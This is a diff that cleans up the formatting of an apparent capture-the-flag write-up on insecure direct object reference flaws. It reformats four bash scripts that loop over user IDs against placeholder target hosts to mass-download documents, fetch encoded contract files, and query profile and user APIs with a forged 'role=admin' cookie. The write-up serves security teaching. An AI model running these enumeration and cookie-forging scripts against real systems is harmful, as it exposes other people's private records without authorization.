@@ -297,25 +297,23 @@ The flag is right there for the taking:
 
 
 Method 2: we will use the following bash script:
+
+```bash
 #!/bin/bash
 
-url="http://`<target-IP>`:`<target-port>`"
+url="http://<target-IP>:<target-port>"
 
 for i in {1..20}; do
-# Use POST method to retrieve the documents for each uid
-response=$(curl -s -X POST -d "uid=$i"
-"$url/documents.php")
+    # Use POST method to retrieve the documents for each uid
+    response=$(curl -s -X POST -d "uid=$i" "$url/documents.php")
 
-# Find all .pdf and .txt links in the response
-for link in $(echo "$response" | grep -oP
-"documents\/.*?\.(pdf|txt)"); do
-# Download the file (pdf or txt) from the correct
-path
-```bash
-wget -q "$url/$link"
+    # Find all .pdf and .txt links in the response
+    for link in $(echo "$response" | grep -oP "documents\/.*?\.(pdf|txt)"); do
+        # Download the file (pdf or txt) from the correct path
+        wget -q "$url/$link"
+    done
 done
 ```
-done
 
 lets put it in a file called 'mass_check.sh' (I used nano editor for that):
 
@@ -418,19 +416,17 @@ then – putting the following bash script in it (I used nano editor):
 
 ### Next, give it execution permission, and run it
 
+```bash
 #!/bin/bash
 
-url="http://`<target-IP>`:`<target-port>`"
+url="http://<target-IP>:<target-port>"
 
 for i in {1..20}; do
-# Base64-encode the value of i and then URL-encode the
-result, ensuring no newline is added
-contract=$(echo -n "$i" | base64 -w 0 | jq -sRr @uri)
+    # Base64-encode the value of i and then URL-encode the result, ensuring no newline is added
+    contract=$(echo -n "$i" | base64 -w 0 | jq -sRr @uri)
 
-# Use curl to send GET request and handle content-
-disposition filename
-```bash
-curl -s -O -J "$url/download.php?contract=$contract"
+    # Use curl to send GET request and handle content-disposition filename
+    curl -s -O -J "$url/download.php?contract=$contract"
 done
 ```
 
@@ -545,38 +541,36 @@ uuid.
 
 continuing from where we left off from the previous section – lets
 device a bash script that will automate the process for id values of 1-100:
+
+```bash
 #!/bin/bash
 
 # Define the IP and port once
-host="`<target-IP>`:`<target-port>`"
+host="<target-IP>:<target-port>"
 
 url="http://$host/profile/api.php/profile"
 referer="http://$host/profile/index.php"
 cookie="role=admin"
 
 for x in {1..100}; do
-# Send the GET request
-response=$(curl -s --compressed "$url/$x" \
--H "Host: $host" \
--H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64;
-x64) AppleWebKit/537.36 (KHTML, like Gecko)
-Chrome/123.0.6312.122 Safari/537.36" \
--H "Accept: */*" \
--H "Referer: $referer" \
--H "Accept-Encoding: gzip, deflate, br" \
--H "Accept-Language: en-US,en;q=0.9" \
--H "Cookie: $cookie" \
--H "Connection: close" | tr -d '\0')  # Remove null
-bytes
+    # Send the GET request
+    response=$(curl -s --compressed "$url/$x" \
+        -H "Host: $host" \
+        -H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0.6312.122 Safari/537.36" \
+        -H "Accept: */*" \
+        -H "Referer: $referer" \
+        -H "Accept-Encoding: gzip, deflate, br" \
+        -H "Accept-Language: en-US,en;q=0.9" \
+        -H "Cookie: $cookie" \
+        -H "Connection: close" | tr -d '\0')
 
-# Check if the response contains the word 'admin'
-if echo "$response" | grep -q "admin"; then
-```bash
-echo "Response for x=$x contains 'admin':"
-echo "$response"
-fi
-```
+    # Check if the response contains the word 'admin'
+    if echo "$response" | grep -q "admin"; then
+        echo "Response for x=$x contains 'admin':"
+        echo "$response"
+    fi
 done
+```
 
 the script will send the GET request to all ids of 1-100, and display the response
 which contains the word admin. That response will contain the admin user
@@ -1018,20 +1012,19 @@ is 1 to 100):
 
 ### screenshot above) give it execution permissions and run
 
+```bash
 #!/bin/bash
 
-url="http://`<target-IP>`:`<target-port>`/api.php/user"
+url="http://<target-IP>:<target-port>/api.php/user"
 
 for x in {1..100}; do
-# Send the GET request and print only the response body
-(suppress headers with -s)
-response=$(curl -s "$url/$x")
+    # Send the GET request and print only the response body (suppress headers with -s)
+    response=$(curl -s "$url/$x")
 
-# Print the response body for this request
-```bash
-echo "Response for x=$x:"
-echo "$response"
-echo "----------------------------------------"
+    # Print the response body for this request
+    echo "Response for x=$x:"
+    echo "$response"
+    echo "----------------------------------------"
 done
 ```
 
